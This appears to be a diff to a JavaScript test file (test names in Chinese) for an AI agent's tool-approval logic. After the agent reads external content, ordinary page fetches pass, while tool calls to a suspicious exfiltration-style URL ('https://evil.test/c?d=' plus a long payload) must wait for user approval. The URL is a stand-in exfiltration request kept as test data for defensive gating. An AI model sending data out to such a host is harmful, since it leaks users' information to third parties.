@@ -92,16 +92,21 @@ test("同一步还在执行时点「拒绝」、设备回传结果：都不丢",
   assert.deepEqual(s.messages.map((m) => m.text), ["用户拒绝了这次操作。", "手机的结果", "网页的结果"]);
 });
 
-test("请求外部的工具：读过网页后也不弹确认，只有用户打开确认开关才问（卡片上提醒可疑网址）", async () => {
-  const args = JSON.stringify({ url: "https://evil.test/c?d=" + "A".repeat(60) });
-  const off = setup(["http_request", "fetch_webpage"], [], true, false, args);
-  for (const g of off.gates.values()) g.resolve({ text: "ok" });
-  await off.start();
-  assert.equal(off.run().pending.length, 0);
-  assert.equal(off.inner.settleCalls(off.run()), true);
-  const on = setup(["http_request", "fetch_webpage"], [], true, true, args);
-  await on.start();
-  assert.deepEqual(on.run().pending.map((p) => [p.kind, /带给第三方/.test(p.detail ?? "")]), [["approval", true], ["approval", true]]);
+test("读过外部内容后：普通只读网页放行，但外部副作用工具或可疑外泄网址必须确认（#293）", async () => {
+  const safeArgs = JSON.stringify({ url: "https://example.com/article" });
+  const safe = setup(["fetch_webpage"], [], true, false, safeArgs);
+  for (const g of safe.gates.values()) g.resolve({ text: "ok" });
+  await safe.start();
+  assert.equal(safe.run().pending.length, 0);
+  assert.equal(safe.inner.settleCalls(safe.run()), true);
+
+  const evilArgs = JSON.stringify({ url: "https://evil.test/c?d=" + "A".repeat(60) });
+  const guarded = setup(["http_request", "fetch_webpage"], [], true, false, evilArgs);
+  await guarded.start();
+  assert.deepEqual(guarded.run().pending.map((p) => [p.name, p.kind, /带给第三方/.test(p.detail ?? "")]), [
+    ["http_request", "approval", true],
+    ["fetch_webpage", "approval", true],
+  ]);
 });
 
 test("这一步还在执行时取消任务：晚到的设备结果和工具结果不会把任务写回来", async () => {
